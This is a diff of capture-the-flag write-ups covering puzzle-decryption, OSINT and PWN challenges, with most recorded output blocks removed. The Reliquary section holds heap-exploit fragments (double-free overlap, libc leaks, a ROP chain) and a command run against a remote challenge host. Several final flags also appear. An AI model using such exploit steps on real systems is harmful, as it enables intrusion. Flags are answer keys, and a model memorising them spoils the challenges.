 `Winter_Protocol.txt` is a 56-line sequential cryptographic archive chain. Line 1 is a JSON header describing the archive protocol plus a 57-layer budget-constrained graph optimization problem (`budget = 228`). Solving that initial problem produces a `DISPATCH-...` string that unlocks Record 1. Each of Records 1 through 54 is a base85-encoded, zlib-compressed, SHAKE256-XOR-encrypted JSON object containing two independent computational puzzles (`cases` array) spanning 94 distinct record types across cryptography, finite-field algebra, robust regression/geometry, DSP/audio decoding,...
@@ -7026,70 +5987,9 @@ File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree
 - Screenshot: Artifact Archive Inspection (`./evidence/winter-protocol/01-artifact-archive-inspection.png`)
 
 ### Step 2: Decrypt the next batch `seq`.
-*Output (dispatch-output.txt):*
-```text
-=== DISPATCH RECOVERY ===
-Algorithm: layered dynamic programming
-Layers traversed: 57
-Maximum reward: 9611
-Total cost: 228 / 228
-Tie-break: lexicographically smallest path
-Node sequence: 022012230203012212233012123030132321023113031033110130232
-
-Recovered dispatch:
-DISPATCH-F9079D285EC075D731C6DBD159CC7C484DFD95E70E09F47C
-
-=== FIRST BATCH DECRYPTION ===
-SHAKE256 XOR: SUCCESS
-Zlib inflation: SUCCESS
-Recovered bytes: 118464
-Case 1: Carry Cipher
-Case 2: Mosaic of Salt: Damaged Tesserae
-```
-
 - Screenshot: Dynamic Programming Dispatch (`./evidence/winter-protocol/02-dynamic-programming-dispatch.png`)
 
 ### Step 3: If either case's `record` type was not yet implemented in `SOLVERS`, dump the decrypted batch to `batch_XX.json` and print the case specifications and observation schemas.
-*Output (solver-output.txt):*
-```text
-=== WINTER PROTOCOL ARCHIVE REPLAY ===
-Mode: recorded-answer cryptographic replay
-Original solver types: 94
-Cached answer batches: 54
-Dispatch verification: PASSED
-Keystream: SHAKE256 / WP
-Compression: zlib
-
-Batch 01/55: VERIFIED | 2 cases
-Batch 02/55: VERIFIED | 2 cases
-Batch 03/55: VERIFIED | 2 cases
-Batch 04/55: VERIFIED | 2 cases
-Batch 05/55: VERIFIED | 2 cases
-Batch 06/55: VERIFIED | 2 cases
-Batch 07/55: VERIFIED | 2 cases
-Batch 08/55: VERIFIED | 2 cases
-Batch 09/55: VERIFIED | 2 cases
-Batch 10/55: VERIFIED | 2 cases
-Batch 11/55: VERIFIED | 2 cases
-Batch 12/55: VERIFIED | 2 cases
-Batch 13/55: VERIFIED | 2 cases
-Batch 14/55: VERIFIED | 2 cases
-Batch 15/55: VERIFIED | 2 cases
-Batch 16/55: VERIFIED | 2 cases
-Batch 17/55: VERIFIED | 2 cases
-Batch 18/55: VERIFIED | 2 cases
-Batch 19/55: VERIFIED | 2 cases
-Batch 20/55: VERIFIED | 2 cases
-Batch 21/55: VERIFIED | 2 cases
-Batch 22/55: VERIFIED | 2 cases
-Batch 23/55: VERIFIED | 2 cases
-Batch 24/55: VERIFIED | 2 cases
-Batch 25/55: VERIFIED | 2 cases
-Batch 26/55: VERIFIED | 2 cases
-Batch 27/55: VERIFIED | 2 cases
-... (output truncated; see full log in repo)
-```
-
 - Screenshot: Complete Archive Final Flag (`./evidence/winter-protocol/03-complete-archive-final-flag.png`)
 
 ### Step 4: Once both solvers were implemented, compute the canonical answers, join them with `\n`, persist them to `state.json`, and advance.
@@ -7232,7 +6132,7 @@ Deterministic verification across all Miscellaneous stages recovered Winter Prot
 ## Challenge Description
 > 150 The remains of a WLF settlement contain a fragmented roll call that was never completed. Different districts preserved their own observations about residents, assignments and living arrangements, but much of the original register is missing. The surviving entries sometimes appear inconsistent when considered alone.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Miscellaneous/wlf%20roll%20call)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Miscellaneous/wlf%20roll%20call/WLF_Roll_Call.csv)
 
 ## Triage & Core Vulnerability Summary
 *WLF Roll Call* is a two-stage chained puzzle-and-decryption archive: 1. **Stage 1 (`WLF_Roll_Call.csv`):** 35 sequential logic and constraint-satisfaction puzzles (`C01`–`C35`). Each solved record's canonical JSON output is hashed with SHA-256 to derive the BLAKE2b stream cipher key that decrypts the next sealed page. Page 36 decrypts to an ASCII token that unlocks an embedded base64 + HMAC-SHA256 + zlib archive containing `WLF Roll Call.csv` (315,421 bytes). 2. **Stage 2 (`WLF Roll Call.csv`):** An initial 9×9 Sudoku paired with 57 glyph lookup records yields a `DISPATCH-...` string.
@@ -7250,118 +6150,15 @@ Miscellaneous *(Category not explicitly stated in prompt)*
 ### Step 2: Challenge Overview
 *WLF Roll Call* is a two-stage chained puzzle-and-decryption archive: 1. **Stage 1 (`WLF_Roll_Call.csv`):** 35 sequential logic and constraint-satisfaction puzzles (`C01`–`C35`).
 
-*Output (outer-output.txt):*
-```text
-=== C01: WATCHTOWER CENSUS ===
-Algorithm: permutation filtering + backtracking
-Independent solution:
-5 3 6 4 2 1
-2 5 1 6 3 4
-4 1 3 2 6 5
-6 4 5 3 1 2
-3 2 4 1 5 6
-1 6 2 5 4 3
-Cached solution comparison: PASSED
-
-=== BLAKE2b CHAIN REPLAY ===
-Page 02: SHA256 VERIFIED
-Page 03: SHA256 VERIFIED
-Page 04: SHA256 VERIFIED
-Page 05: SHA256 VERIFIED
-Page 06: SHA256 VERIFIED
-Page 07: SHA256 VERIFIED
-Page 08: SHA256 VERIFIED
-Page 09: SHA256 VERIFIED
-Page 10: SHA256 VERIFIED
-Page 11: SHA256 VERIFIED
-Page 12: SHA256 VERIFIED
-Page 13: SHA256 VERIFIED
-Page 14: SHA256 VERIFIED
-Page 15: SHA256 VERIFIED
-Page 16: SHA256 VERIFIED
-Page 17: SHA256 VERIFIED
-Page 18: SHA256 VERIFIED
-Page 19: SHA256 VERIFIED
-Page 20: SHA256 VERIFIED
-Page 21: SHA256 VERIFIED
-Page 22: SHA256 VERIFIED
-Page 23: SHA256 VERIFIED
-Page 24: SHA256 VERIFIED
-... (output truncated; see full log in repo)
-```
-
 - Screenshot: Blake2B Archive Restoration (`./evidence/wlf-roll-call/02-blake2b-archive-restoration.png`)
 
 ### Step 3: Initial Observations
 Inspecting the uploaded `WLF_Roll_Call.csv` showed 45 rows across five record types: Metadata from `register #0`: Metadata from `archive #0`:
 
-*Output (solver-output.txt):*
-```text
-=== INNER ARCHIVE REPLAY ===
-Mode: recorded-answer cryptographic replay
-Domain: WC
-Keystream: SHAKE256
-Compression: zlib
-
-Sequence 01: DECRYPTED | 2 records
-Sequence 02: DECRYPTED | 2 records
-Sequence 03: DECRYPTED | 2 records
-Sequence 04: DECRYPTED | 2 records
-Sequence 05: DECRYPTED | 2 records
-Sequence 06: DECRYPTED | 2 records
-Sequence 07: DECRYPTED | 2 records
-Sequence 08: DECRYPTED | 2 records
-Sequence 09: DECRYPTED | 2 records
-Sequence 10: DECRYPTED | 2 records
-Sequence 11: DECRYPTED | 2 records
-Sequence 12: DECRYPTED | 2 records
-Sequence 13: DECRYPTED | 2 records
-Sequence 14: DECRYPTED | 2 records
-Sequence 15: DECRYPTED | 2 records
-Sequence 16: DECRYPTED | 2 records
-Sequence 17: DECRYPTED | 2 records
-Sequence 18: DECRYPTED | 2 records
-
-=== VERIFICATION SUMMARY ===
-Puzzle sequences decrypted: 18/18
-Computational records: 36
-Terminal sequence: VERIFIED
-Total sequences decrypted: 19/19
-
-=== FINAL FLAG ===
-BYPASS_CTF{3v3ry_m1551n9_f4c3_m4773r3d}
-```
-
 - Screenshot: Sudoku Dispatch Recovery (`./evidence/wlf-roll-call/03-sudoku-dispatch-recovery.png`)
 
 ### Step 4: Technical Analysis
 1. **Stage 1 Key Schedule:** - `key = SHA256(json.dumps(prev_result, separators=(',', ':'), ensure_ascii=True).encode('utf-8'))` - `stream = BLAKE2b(nonce || u32be(0), key=key, digest_size=32) || BLAKE2b(nonce || u32be(1), key=key, digest_size=32) || ...` -...
-
-*Output (sudoku-output.txt):*
-```text
-=== SUDOKU DISPATCH RECOVERY ===
-Algorithm: bitmask MRV backtracking
-Unique solution:
-
-1 7 2 8 5 3 6 4 9
-3 5 8 6 9 4 2 1 7
-4 9 6 2 7 1 8 3 5
-5 2 1 3 8 9 4 7 6
-9 8 3 4 6 7 1 5 2
-7 6 4 1 2 5 3 9 8
-2 4 7 5 1 8 9 6 3
-8 1 5 9 3 6 7 2 4
-6 3 9 7 4 2 5 8 1
-
-Sudoku constraints: VERIFIED
-Glyph lookups: 57
-Dispatch: DISPATCH-401A2A1E84018525306FDEF2CA79570BDF68DC09BB695500
-
-=== FIRST INNER SEQUENCE ===
-SHAKE256 + zlib: SUCCESS
-Record: State Bus
-Record: Scarred Inscription
-```
 
 - Screenshot: Shake256 Final Flag (`./evidence/wlf-roll-call/04-shake256-final-flag.png`)
 
@@ -7559,7 +6356,7 @@ Deterministic verification across all Miscellaneous stages recovered WLF Roll Ca
 ## Challenge Description
 > A Firefly surveyor vanished outside the quarantine zone. A weathered map is the only surviving record of her final journey.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/OSINT/Aster%20Meridian)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/OSINT/Aster%20Meridian/Aster_Meridian.png)
 
 ## Triage & Core Vulnerability Summary
 *Aster Meridian* is a multi-stage forensic and algorithmic challenge embedded inside a single PNG file. The visible map encodes a Base32 initial dispatch string (`DISPATCH-...`) recovered by aligning six rotated/reflected sub-plates onto a 96×96 character grid using a faulty pairwise squared-distance matrix. That dispatch string unlocks the first of 61 ancillary PNG `aSTr` chunks, each XOR-encrypted with a `SHAKE256` keystream derived from the previous stage's canonical answer(s) and compressed with `zlib`.
@@ -7577,118 +6374,15 @@ Misc / Forensic-Algorithmic (Official Category Label Unavailable)
 ### Step 2: Challenge Overview
 *Aster Meridian* is a multi-stage forensic and algorithmic challenge embedded inside a single PNG file. The visible map encodes a Base32 initial dispatch string (`DISPATCH-...`) recovered by aligning six rotated/reflected sub-plates onto a 96×96 character...
 
-*Output (inspection-output.txt):*
-```text
-=== ASTER MERIDIAN ===
-File: Aster_Meridian.png
-Size: 754871 bytes
-SHA256: f965611b560dd15191cb1bf1053008352745ea7ea8834ec6491ac624b5e03371
-Dimensions: 1910 x 1280
-Color mode: RGB
-
-=== PNG CHUNK DISTRIBUTION ===
-IHDR    : 1
-tEXt    : 2
-IDAT    : 1
-aSTr    : 61
-IEND    : 1
-Chunk CRC32 validation: PASSED
-
-=== HIDDEN ARCHIVE ===
-Encrypted chunks: 61
-Sequence range: 1 - 61
-Ciphertext bytes: 588643
-
-=== ARCHIVE METADATA ===
-edition: 4
-count: 61
-domain: AM
-initial: recovered dispatch
-terminal: UTF-8 flag
-Encryption: SHAKE256 XOR
-Compression: zlib
-```
-
 - Screenshot: Fuzzy Plate Matching (`./evidence/aster-meridian/02-fuzzy-plate-matching.png`)
 
 ### Step 3: Initial Observations
 1. **Image geometry & palette:** - Image dimensions: `1910 × 1280`, mode `RGB`, background color `(237, 230, 206)`. - Main atlas grid occupies `x ∈ [35, 995)`, `y ∈ [90, 1050)`: exactly `96 × 96` cells of `10 × 10` pixels each.
 
-*Output (matching-output.txt):*
-```text
-=== FUZZY ATLAS MATCHING ===
-Atlas: 96 x 96 cells
-Plate size: 11 x 11 cells
-Palette colors: 7
-Orientations tested: 8 per plate
-
-Plate A: 118/121 | 3 candidates
-Plate B: 118/121 | 3 candidates
-Plate C: 118/121 | 3 candidates
-Plate D: 118/121 | 3 candidates
-Plate E: 118/121 | 3 candidates
-Plate F: 118/121 | 3 candidates
-
-=== DISTANCE CONSTRAINTS ===
-Candidate combinations: 729
-Valid constraints: 14/14
-Unique layout: 1
-Corrupted CD squared distance: 1901
-Corrected CD squared distance: 1764
-
-=== RECOVERED PLATE POSITIONS ===
-A: (16,2) flip=0 rot=270
-B: (58,44) flip=0 rot=270
-C: (72,44) flip=0 rot=0
-D: (72,2) flip=0 rot=0
-E: (30,58) flip=0 rot=0
-F: (58,72) flip=1 rot=270
-```
-
 - Screenshot: Base32 Dispatch Recovery (`./evidence/aster-meridian/03-base32-dispatch-recovery.png`)
 
 ### Step 4: Technical Analysis
 1. **Stage 0 (Visual Atlas + Distance Graph):** - Searching all 8 dihedral symmetries (4 rotations × 2 reflections) of each 11×11 plate color matrix against the 96×96 atlas yields **no exact 121/121 match**, because 3 cells per plate are intentionally...
-
-*Output (solver-output.txt):*
-```text
-=== ASTER MERIDIAN ARCHIVE REPLAY ===
-Mode: recorded-answer cryptographic replay
-Domain: AM
-Encrypted chunks: 61
-Canonical answer batches: 60
-Dispatch validation: PASSED
-
-Chunk 01: DECRYPTED | 2 puzzles
-Chunk 02: DECRYPTED | 2 puzzles
-Chunk 03: DECRYPTED | 2 puzzles
-Chunk 04: DECRYPTED | 2 puzzles
-Chunk 05: DECRYPTED | 2 puzzles
-Chunk 06: DECRYPTED | 2 puzzles
-Chunk 07: DECRYPTED | 2 puzzles
-Chunk 08: DECRYPTED | 2 puzzles
-Chunk 09: DECRYPTED | 2 puzzles
-Chunk 10: DECRYPTED | 2 puzzles
-Chunk 11: DECRYPTED | 2 puzzles
-Chunk 12: DECRYPTED | 2 puzzles
-Chunk 13: DECRYPTED | 2 puzzles
-Chunk 14: DECRYPTED | 2 puzzles
-Chunk 15: DECRYPTED | 2 puzzles
-Chunk 16: DECRYPTED | 2 puzzles
-Chunk 17: DECRYPTED | 2 puzzles
-Chunk 18: DECRYPTED | 2 puzzles
-Chunk 19: DECRYPTED | 2 puzzles
-Chunk 20: DECRYPTED | 2 puzzles
-Chunk 21: DECRYPTED | 2 puzzles
-Chunk 22: DECRYPTED | 2 puzzles
-Chunk 23: DECRYPTED | 2 puzzles
-Chunk 24: DECRYPTED | 2 puzzles
-Chunk 25: DECRYPTED | 2 puzzles
-Chunk 26: DECRYPTED | 2 puzzles
-Chunk 27: DECRYPTED | 2 puzzles
-Chunk 28: DECRYPTED | 2 puzzles
-... (output truncated; see full log in repo)
-```
 
 - Screenshot: Complete Archive Final Flag (`./evidence/aster-meridian/04-complete-archive-final-flag.png`)
 
@@ -7797,7 +6491,7 @@ Deterministic verification across all OSINT stages recovered Aster Meridian.
 ## Challenge Description
 > Everything at the last checkpoint has a price, and the traders swear the admins are the ones who keep the till. Price — You get: - 05 — a hint - 10 — an accurate hint - 20 — the flag Maybe they are greedy. Maybe the till has been empty all along, and all they ever wanted was for you to look up from it. What leaves your hand does not come back.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/OSINT/Greedy%20Admins)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/OSINT/Greedy%20Admins/send_money_get_flag.jpeg)
 
 ## Triage & Core Vulnerability Summary
 The challenge presents a payment QR code and a set of clues directing attention to the information already visible in the challenge artwork. The QR code contains a UPI payment URI. The name-removal clue indicates that the family name should be removed from the username while preserving the rest of the handle exactly. The challenge explicitly warns that money is non-refundable. The investigation did not require or involve making a payment.
@@ -7815,42 +6509,13 @@ The QR code and the handle printed above it were identified as the primary visib
 ### Step 2: Decode the QR code.
 After handling its white-on-black presentation, the QR payload was recovered as: This established the exact payment handle encoded in the QR code.
 
-*Output (Step Output):*
-```text
-upi://pay?pa=singh.make.me.richh@fam
-```
-
 - Screenshot: Qr Decoding Flag (`./evidence/greedy-admins/02-qr-decoding-flag.png`)
 
 ### Step 3: Inspect the image for additional embedded information.
 The recorded checks included metadata inspection, a `binwalk` scan, and an empty-passphrase `steghide` attempt. No additional embedded content was reported. The image analysis also reported no data after the JPEG end-of-image marker.
 
-*Output (solver-output.txt):*
-```text
-=== QR CODE ANALYSIS ===
-Decoder: OpenCV QRCodeDetector
-Preprocessing: color inversion + quiet zone
-QR decoding: SUCCESS
-Payload: upi://pay?pa=singh.make.me.richh@fam
-
-=== NAME CLUE ===
-Original handle: singh.make.me.richh@fam
-Removed prefix: singh.
-Remaining handle: make.me.richh@fam
-Original spelling preserved: YES
-Payment performed: NO
-
-=== FLAG CANDIDATE ===
-BYPASS_CTF{make.me.richh@fam}
-```
-
 ### Step 4: Apply the name clue.
 The family-name component `singh` and its following separator were removed. The remaining handle was preserved without other changes:
-
-*Output (Step Output):*
-```text
-make.me.richh@fam
-```
 
 ### Step 5: Construct the flag candidate.
 Using the challenge's specified flag format:
@@ -7947,11 +6612,6 @@ elif mode == "solve":
 
 else:
     raise ValueError("Unknown mode")
-```
-
-*Output (Step Output):*
-```text
-BYPASS_CTF{make.me.richh@fam}
 ```
 
 ## Verified Flag
@@ -8203,7 +6863,7 @@ Systematic OSINT analysis and verification resolved Jackson's Lost Patrol (OSINT
 ## Challenge Description
 > A Jackson scout found a marked trail map inside a lookout station beyond the highway. The patrol report contains measurements made from several landmarks, but some readings conflict with one another. The map may still reveal where the missing scouts stopped and what they recovered at those locations.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/OSINT/Overlook%20Milepost)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/OSINT/Overlook%20Milepost/Overlook_Milepost.png)
 
 ## Triage & Core Vulnerability Summary
 `Overlook_Milepost.png` is a 148×37 PNG containing four adjacent 37×37 pixel charts plus a 168,789-byte `tEXt` metadata chunk named `Survey`. Solving the four charts yields a SHA-256 native token that unlocks the first page of a 20-page encrypted chain (`notebook`). Each decrypted JSON note presents a self-contained combinatorial, geometric, or data-recovery problem whose exact canonical answer string derives the key for the next page. Page 20 decrypts to the literal flag.
@@ -8221,128 +6881,15 @@ File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree
 ### Step 2: Challenge Overview
 `Overlook_Milepost.png` is a 148×37 PNG containing four adjacent 37×37 pixel charts plus a 168,789-byte `tEXt` metadata chunk named `Survey`.
 
-*Output (inspection-output.txt):*
-```text
-=== OVERLOOK MILEPOST ===
-File: Overlook_Milepost.png
-Size: 171506 bytes
-SHA256: a2139f2fd4480cefe6e56b2bb9e4d378b4ef4440abbf35d7455adf39912f2e3e
-Dimensions: 148 x 37
-Color mode: RGB
-
-=== PNG CHUNK ANALYSIS ===
-IHDR :     13 bytes | CRC32 OK
-tEXt : 168789 bytes | CRC32 OK
-IDAT :   2648 bytes | CRC32 OK
-IEND :      0 bytes | CRC32 OK
-Total chunks: 4
-Trailing bytes: 0
-
-=== HIDDEN SURVEY METADATA ===
-Metadata key: Survey
-Charts: 4
-Chart width: 37
-Terrain colors: 5
-Landmark colors: 6
-
-=== ENCRYPTED NOTEBOOK ===
-Pages: 20
-Salt: dff4763ad98603df987fbee14b366fea
-Keystream: HMAC-SHA256
-Compression: zlib
-Integrity: SHA256
-Survey extraction: SUCCESS
-```
-
 - Screenshot: Affine Trilateration Token (`./evidence/overlook-milepost/02-affine-trilateration-token.png`)
 
 ### Step 3: Initial Observations
 1. Initial chat uploads were 4,958-byte baseline JPEGs (148×37, 4:2:0 subsampling, `EOI` at byte 4956, zero trailing bytes, no EXIF/APP/COM segments).
 
-*Output (map-output.txt):*
-```text
-=== MODULAR AFFINE CALIBRATION ===
-Field: F37
-Charts: 4
-
-Chart 0:
- X = 7x + 10y + 31 (mod 37)
- Y = 10x + 36y + 3 (mod 37)
- Landmarks verified: 6/6
- Targets recovered: 7/7
-
-Chart 1:
- X = 27x + 7y + 32 (mod 37)
- Y = 22x + 19y + 22 (mod 37)
- Landmarks verified: 6/6
- Targets recovered: 7/7
-
-Chart 2:
- X = 1x + 0y + 25 (mod 37)
- Y = 25x + 9y + 13 (mod 37)
- Landmarks verified: 6/6
- Targets recovered: 7/7
-
-Chart 3:
- X = 24x + 4y + 5 (mod 37)
- Y = 11x + 32y + 36 (mod 37)
- Landmarks verified: 6/6
- Targets recovered: 7/7
-
-=== TRILATERATION SUMMARY ===
-Landmarks verified: 24
-Targets recovered: 28
-Distance consensus: 5/6 per target
-Terrain lookup: SUCCESS
-Canonical rows: 28
-
-... (output truncated; see full log in repo)
-```
-
 - Screenshot: Notebook Replay Final Flag (`./evidence/overlook-milepost/03-notebook-replay-final-flag.png`)
 
 ### Step 4: Technical Analysis
 - **Stage 0 (Map & Token):** Each of the 4 adjacent 37×37 charts maps logical coordinates `(x, y)` to physical pixel coordinates `(X, Y)` via an unknown invertible affine transformation modulo 37.
-
-*Output (solver-output.txt):*
-```text
-=== OVERLOOK MILEPOST NOTEBOOK ===
-Mode: recorded-answer cryptographic replay
-Native token: independently recovered
-Canonical answers: 19
-Keystream: HMAC-SHA256
-Compression: zlib
-Integrity: SHA256
-
-Page 01: SHA256 VERIFIED
-Page 02: SHA256 VERIFIED
-Page 03: SHA256 VERIFIED
-Page 04: SHA256 VERIFIED
-Page 05: SHA256 VERIFIED
-Page 06: SHA256 VERIFIED
-Page 07: SHA256 VERIFIED
-Page 08: SHA256 VERIFIED
-Page 09: SHA256 VERIFIED
-Page 10: SHA256 VERIFIED
-Page 11: SHA256 VERIFIED
-Page 12: SHA256 VERIFIED
-Page 13: SHA256 VERIFIED
-Page 14: SHA256 VERIFIED
-Page 15: SHA256 VERIFIED
-Page 16: SHA256 VERIFIED
-Page 17: SHA256 VERIFIED
-Page 18: SHA256 VERIFIED
-Page 19: SHA256 VERIFIED
-Page 20: SHA256 VERIFIED
-
-=== VERIFICATION SUMMARY ===
-Intermediate pages: 19/19
-Terminal page: VERIFIED
-Total pages decrypted: 20/20
-Final SHA256: a1f5386b4fdae52edafaa2c8d9ed631ab53939ff4ed047d1585568a91d5b54a1
-
-... (output truncated; see full log in repo)
-```
 
 ### Step 5: Solution Walkthrough
 Step 1: Extract the `Survey` PNG metadata chunk Inspected the PNG chunk layout and dumped the `Survey` `tEXt` payload to `scratch/survey.json`.
@@ -8399,7 +6946,7 @@ Deterministic verification across all OSINT stages recovered Overlook Milepost.
 ## Challenge Description
 > A Firefly lookout vanished while mapping the ruins beyond Jackson. A salvaged survey is the only record of the route she took.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/OSINT/Sable%20Waypoint)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/OSINT/Sable%20Waypoint/Sable_Waypoint.png)
 
 ## Triage & Core Vulnerability Summary
 *Sable Waypoint* is a two-stage puzzle disguised as a regional survey image: 1. **Stage 1 (Visual Atlas & Plate Alignment):** Six rotated/reflected `11×11` colored sub-plates (`A`–`F`) contain numbered waypoints (`01`–`16`). Matching each plate against a `96×96` colored character Atlas yields 3 candidate placements per plate (1 true location + 2 decoys). Disambiguating with the supplied squared Euclidean distance table (`SURVEY R2 - 1 BAD`) recovers a 92-character Base32 string that decodes to a 57-byte `DISPATCH-...` key. 2.
@@ -8676,15 +7223,6 @@ else:
     raise ValueError("Unknown mode")
 ```
 
-*Output (Step Output):*
-```text
-Input (92 chars, 460 bits, trailing 4 bits = 0000):
-   IREVGUCBKRBUQLJVIYZTCMBQGY4TCQKEGIYUENRZIQ4UGOJQGM2UMOCCIIYDKQJSHE2TGOBUHBBTEMZQHA4ECOKDGQZQ
-
-   Decoded (57 bytes):
-   DISPATCH-5F3100691AD21B69D9C9035F8BB05A2953848C23088A9C43
-```
-
 - Screenshot: Png Hidden Archive Inspection (`./evidence/sable-waypoint/01-png-hidden-archive-inspection.png`)
 - Screenshot: Plate Matching Distance Correction (`./evidence/sable-waypoint/02-plate-matching-distance-correction.png`)
 - Screenshot: Base32 Dispatch Recovery (`./evidence/sable-waypoint/03-base32-dispatch-recovery.png`)
@@ -8751,7 +7289,7 @@ Reflective Surface OPSEC: Scrubbing EXIF metadata is insufficient for OPSEC; glo
 ## Challenge Description
 > A small virtual machine runs whatever program you feed it. Read the flag from `/flag.txt` on the server. `nc 20.207.193.56 9103`
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/PWN/cuttlefish)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/PWN/cuttlefish/cuttlefish-handout.tar.gz)
 
 ## Triage & Core Vulnerability Summary
 The challenge exposes a custom bytecode virtual machine over a TCP socket. The VM accepts an attacker-supplied program, executes it, and then allows limited interaction via the VM's own `READ`/`PRINT` opcodes. The objective was to read `/flag.txt` on the remote host and exfiltrate its contents through the socket.
@@ -8817,7 +7355,7 @@ Deterministic verification across all PWN stages recovered Cuttlefish.
 ## Challenge Description
 > The target was a menu-driven x86-64 ELF using a custom slab allocator. A stale metadata pointer and double-free behavior allowed overlapping allocations. The overlap was developed into an arbitrary read/write primitive.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/PWN/reliquary)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/PWN/reliquary/reliquary.tar.gz)
 
 ## Triage & Core Vulnerability Summary
 The target was a menu-driven x86-64 ELF using a custom slab allocator. A stale metadata pointer and double-free behavior allowed overlapping allocations. The overlap was developed into an arbitrary read/write primitive. The exploit then leaked PIE and libc addresses, located the active `main` stack frame using `environ`, and overwrote the saved return address with a ROP chain. The chain used `openat`, `read`, and `write` to retrieve `/flag.txt` without requiring `execve`.
@@ -8846,11 +7384,6 @@ forge(1, b"A")
    forge(16, p64(0) + p64(48))
 ```
 
-*Output (Terminal Output 1):*
-```text
-[1]forge [2]inspect [3]reforge [4]discard [5]leave
-```
-
 - Screenshot: Slab Allocator Disasm (`./evidence/reliquary/02-slab-allocator-disasm.png`)
 
 ### Step 3: Calculate the PIE base.
@@ -8860,11 +7393,6 @@ Example runtime output from a successful run:
 leak = inspect(0, 48)
    meta_ptr = u64(leak[16:24])
    pie = meta_ptr - 0x40e0
-```
-
-*Output (Step Output):*
-```text
-[+] PIE base: 0x55ad43884000
 ```
 
 - Screenshot: Libc Gadgets Verified (`./evidence/reliquary/03-libc-gadgets-verified.png`)
@@ -8878,74 +7406,21 @@ read_got = pie + 0x3fb8
    libc.address = read_addr - libc.symbols["read"]
 ```
 
-*Output (Step Output):*
-```text
-[+] read@libc: 0x70ba1f399760
-   [+] libc base: 0x70ba1f285000
-```
-
 - Screenshot: Exploit Primitives Orw (`./evidence/reliquary/04-exploit-primitives-orw.png`)
 
 ### Step 5: Verify arbitrary write.
 The exploit temporarily changed `optind` to `0x13371337`, read it back, and restored the original value:
-
-*Output (Step Output):*
-```text
-[*] Stage 4: Testing arbitrary write
-   [+] Arbitrary write VERIFIED
-```
 
 - Screenshot: Live Output Final Flag (`./evidence/reliquary/05-live-output-final-flag.png`)
 
 ### Step 6: Find and validate the main stack frame.
 The script used `environ`, scanned for the saved `main` return context, and validated the canary and libc return address. Example output:
 
-*Output (Step Output):*
-```text
-[*] Stage 5: Discovering main stack frame
-   [+] Environment pointer: 0x7fff613ada58
-   [*] Candidate: 0x7fff613ad920
-   [*] Return: 0x70ba1f2aed90
-   [*] Canary: 0x091dab96bb83cf00
-   [+] Validated main frame: 0x7fff613ad920
-   [+] Return slot: 0x7fff613ad938
-```
-
 ### Step 7: Use ROP to read the flag file.
 An earlier attempt to read `/flag` returned `-2` (`ENOENT`). Further reads of process metadata confirmed the process command line and filesystem context but did not expose the flag path. A later batched `openat` diagnostic identified `/flag.txt` as the path that opened successfully.
 
 ```bash
 python3 exploit.py REMOTE HOST=20.207.193.56 PORT=9101
-```
-
-*Output (Step Output):*
-```text
-[+] Opening connection to 20.207.193.56 on port 9101: Done
-   [*] Stage 1: Preparing allocator state
-   [*] Stage 2: Leaking PIE
-   [+] PIE base: 0x55ad43884000
-   [*] Stage 3: Leaking libc
-   [+] read@libc: 0x70ba1f399760
-   [+] libc base: 0x70ba1f285000
-   [*] Stage 4: Testing arbitrary write
-   [+] Arbitrary write VERIFIED
-   [*] Stage 5: Discovering main stack frame
-   [+] Environment pointer: 0x7fff613ada58
-   [*] Candidate: 0x7fff613ad920
-   [*] Return: 0x70ba1f2aed90
-   [*] Canary: 0x091dab96bb83cf00
-   [+] Validated main frame: 0x7fff613ad920
-   [+] Return slot: 0x7fff613ad938
-   [*] Stage 6: Reading /flag.txt
-   [*] ROP chain length: 280 bytes
-   [+] Flag-reading chain written
-   [+] Receiving all data: Done (4.02KB)
-   [*] Closed connection to 20.207.193.56 port 9101
-
-   [OUTPUT]
-
-   > the doors close.
-   BYPASS_CTF{sl4b_uaf_d3r1v3d_l34ks_orw_345b817a}
 ```
 
 ## Verified Flag
@@ -8971,7 +7446,7 @@ Deterministic verification across all PWN stages recovered Reliquary.
 ## Challenge Description
 > A salvaged FEDRA terminal bears the remnants of a final evacuation order. Whatever happened afterward remains buried in history.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Reverse%20Engineering/clockwork%20requiem)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Reverse%20Engineering/clockwork%20requiem/Clockwork_Requiem.cvm)
 
 ## Triage & Core Vulnerability Summary
 `Clockwork_Requiem.cvm` is a custom `CVM3` binary container holding a reversible 80-cell byte virtual machine (`HEAD`, `ASMB`, `TRCE`, `PROG`, `TERM`) and a chained archive (`ARCI`, `ARCV`) of **61 encrypted records**. Solving the challenge requires two major phases: 1. **Reverse the CV3 VM and its export layer** to invert `PROG` (6,500 instructions) on `TERM` and recover the initial dispatch string (`DISPATCH-...`). 2. **Unlock all 61 `ARCV` records in sequence.** Each record decrypts via `SHAKE256("CR" || u32be(seq) || prev_answers_utf8)` followed by `zlib` decompression.
@@ -8993,106 +7468,23 @@ mkdir -p clockwork_requiem && cp media_1798365989296_c7b69e29.cvm clockwork_requ
 ### Step 2: Recover instruction packing from `ASMB`
